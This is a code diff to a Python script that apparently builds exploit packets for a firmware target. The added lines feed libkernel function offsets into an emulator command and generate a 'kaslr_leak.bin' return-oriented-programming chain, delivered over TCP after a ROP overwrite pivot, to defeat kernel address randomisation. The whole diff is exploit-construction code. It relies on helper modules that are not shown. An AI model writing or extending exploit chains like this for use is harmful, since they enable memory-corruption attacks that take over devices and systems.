@@ -71,6 +71,17 @@ def main():
     if 'sync_obj_direct' in sn:
         cmd.append(f'sync_obj_direct=0x{sn["sync_obj_direct"]:x}')
 
+    # LK offsets for KASLR leak chain interception
+    from offsets import LK_WRAPPERS
+    if fw in LK_WRAPPERS:
+        lk = LK_WRAPPERS[fw]
+        lk_keys = ['socket', 'write', 'read', 'close', 'pipe2', 'getpid',
+                    'mmap', 'recvfrom', 'sendmsg', 'setsockopt', 'connect',
+                    'sysctlbyname', 'kernel_dlsym', 'clean_syscall']
+        for k in lk_keys:
+            if k in lk:
+                cmd.append(f'lk_{k}=0x{lk[k]:x}')
+
     # Generate packet files for the emulator tests
     try:
         sys.path.insert(0, os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
@@ -99,7 +110,7 @@ def main():
 
         # ROP overwrite for TCP pivot
         try:
-            from rop import set_firmware
+            from rop import set_firmware, wrap
             set_firmware(fw)
             rop_pkt = expl.craft_rop_overwrite(
                 N, LC, LK, chunk_off, t2_cb_off, t2_arg_off,
@@ -108,6 +119,19 @@ def main():
                 f.write(rop_pkt)
         except Exception as e2:
             print(f'Warning: could not generate rop_overwrite.bin: {e2}')
+
+        # KASLR leak chain (delivered via TCP after pivot)
+        try:
+            from kaslr_leak import build_kaslr_leak
+            BUF = N + sn['buf_recv']
+            CONN_FD = BUF + 0x1000
+            PAYLOAD_DEST = BUF + 0x40000
+            kaslr_chain = build_kaslr_leak(N, LC, LK, BUF + 0x50, CONN_FD, PAYLOAD_DEST)
+            kaslr_wrapped = wrap(kaslr_chain, BUF)
+            with open(os.path.join(fw_dir, 'kaslr_leak.bin'), 'wb') as f:
+                f.write(kaslr_wrapped)
+        except Exception as e3:
+            print(f'Warning: could not generate kaslr_leak.bin: {e3}')
     except Exception as e:
         print(f'Warning: could not generate packet files: {e}')
 
